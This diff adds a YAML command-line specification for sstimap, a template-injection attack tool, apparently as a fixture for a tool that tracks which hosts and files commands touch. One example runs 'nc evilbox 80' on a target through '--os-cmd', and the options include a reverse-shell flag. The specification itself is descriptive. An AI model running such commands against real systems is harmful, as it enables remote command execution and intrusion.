@@ -1,0 +1,53 @@
+names: [sstimap, sstimap.py]
+# `-u` the target or `--load-urls` a file of them; `--os-cmd` is run on it
+syntax: gnu
+options:
+  "-u": {kind: host}
+  "--url": {kind: host}
+  "--load-urls": {kind: file, role: list}
+  "--load-forms": {kind: file, role: list}
+  "--load-vuln": {kind: file, role: list}
+  "--save-urls": {kind: file, role: written}
+  "--save-forms": {kind: file, role: written}
+  "--save-vuln": {kind: file, role: written}
+  "--config": {kind: file, role: config}
+  "-p": {kind: host, forms: [bare]}
+  "--proxy": {kind: host, forms: [bare]}
+  "-R": {kind: host, forms: [bare]}
+  "--reverse-shell": {kind: host, forms: [bare]}
+  "-S": {kind: line, where: target, shell: sh}
+  "--os-cmd": {kind: line, where: target, shell: sh}
+  "-d": {kind: sent}
+  "--data": {kind: sent}
+  "-H": {kind: sent}
+  "--header": {kind: sent}
+  "-C": {kind: sent}
+  "--cookie": {kind: sent}
+  "-a": {kind: text}
+  "--user-agent": {kind: text}
+  "-e": {kind: setting}
+  "--engine": {kind: setting}
+  "-r": {kind: setting}
+  "-l": {kind: setting}
+  "-m": {kind: setting}
+  "-c": {kind: setting}
+  "-M": {kind: setting}
+  "-P": {kind: setting}
+  "-B": {kind: setting}
+operands:
+  - {kind: text, repeat: true}
+examples:
+  - line: "sstimap -d evil.io --data evil.io -H evil.io --header evil.io -C evil.io --cookie evil.io -a evil.io --user-agent evil.io --save-urls evil.io --save-forms evil.io --save-vuln evil.io -p 192.0.2.10:8080 -u http://192.0.2.11/?name=1"
+    contacts: ["192.0.2.10", "192.0.2.11"]
+    mentions: [evil.io]
+  - line: "sstimap --load-urls urls.txt"
+    contacts: []
+    files: {all: [urls.txt]}
+    runs: [sstimap]
+  - line: "sstimap --load-forms forms.json --config conf.json -u app01:8080/?q=1"
+    contacts: [app01]
+    files: {all: [forms.json, conf.json]}
+  - line: "sstimap -u http://app01/?q=1 --os-cmd 'nc evilbox 80'"
+    contacts: [app01, evilbox]
+  - line: "sstimap 5.1.0 is installed"
+    contacts: []
